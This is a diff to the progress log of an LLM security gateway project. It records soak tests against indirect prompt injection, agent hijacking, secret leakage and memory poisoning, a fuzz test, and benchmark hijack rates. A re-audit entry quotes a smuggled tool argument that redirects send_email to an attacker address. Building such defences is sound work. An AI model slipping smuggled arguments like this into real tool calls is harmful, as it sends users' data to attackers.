@@ -84,7 +84,12 @@
   - Created `backend/runtime_cli.py` (`init-profile`, `check-prompt`, `redteam`, `verify-audit` via env-var token) + `backend/tests/test_runtime_cli.py`.
   - Created `docs/PRODUCTION_CHECKLIST.md` + updated `README.md` with `GET /runtime-console` callout.
   - **Real-TCP 100-Request Mixed HTTP/SSE Soak (`docs/runtime-proxy-soak.json`, real `uvicorn` OS subprocess + real loopback OpenAI upstream, `numpy_loaded: false`):** **`104.25 req/s`** (`0.959s`), `benign_ok 30/30`, `off_topic_blocked 25/25` (`0` upstream calls, `1,090` tokens saved), `indirect_injection 20/20` (`update_ticket` survived, `send_email` stripped, `0` hijacks), `sse_leak 15/15` (`0` secret/canary leaks), `memory_quarantined 10/10`, `audit_verify: ok: true` (`201` entries).
-- **Full CI/CD Verification:** `ruff check` (0 errors), **`pytest -q` (`591 passed in 66.37s`)**, `eval_benchmark.py` (**PASS**: agent hijacks `100% → 0%`, text attacks `34.2% → 2.0%`), `verify_release.py` (**PASS**), `frontend` `oxlint` (0 warnings/0 errors) + Vite build (`139ms`), `backend.preflight` (`ok: true`, 0 failures).
+- **Wave 9 Polish, Re-Audit, Metrics, Fuzzing & Architecture Guide (`f952127` → current `work_best`):**
+  - Second-pass security re-audit (`verifier`): **all 8/8 original findings verified PASS**, plus caught & closed 1 extra `list[dict]` smuggling edge case in `backend/dual_channel.py` (`send_email(items=[{"recipient": "attacker@evil.com"}])`).
+  - `backend/gateway.py`: added 6 operator-auth Runtime OS Prometheus metrics to `GET /metrics` (`firebreak_runtime_tokens_saved_total`, `ingress_blocks_total`, `taint_blocks_total`, `output_blocks_total`, `output_redactions_total`, `gray_band_rate`).
+  - `backend/tests/test_runtime_fuzz.py`: deterministic 300-case fuzz test across ingress, dual-channel, output shield, and shadow auto-discovery (`0` unhandled exceptions, `< 250 ms`/case, zero `numpy`).
+  - `docs/RUNTIME_ARCHITECTURE.md`: plain-English engineering guide with ASCII lifecycle diagram, 12-module map, verbatim benchmark/soak numbers, and honest limits.
+- **Full CI/CD Verification:** `ruff check` (0 errors), **`pytest -q` (`593 passed in 65.00s`)**, `eval_benchmark.py` (**PASS**: agent hijacks `100% → 0%`, text attacks `34.2% → 3.1%`), `verify_release.py` (**PASS**), `frontend` `oxlint` (0 warnings/0 errors) + Vite build (`142ms`), `backend.preflight` (`ok: true`, 0 failures).
 
 ## Active Swarm Workers (`Gemini Neon (XHigh)` coordinator, `Gemini Helium (Medium)` workers)
 - `physics-lab` (running Wave 6 live-TCP & soak tests)
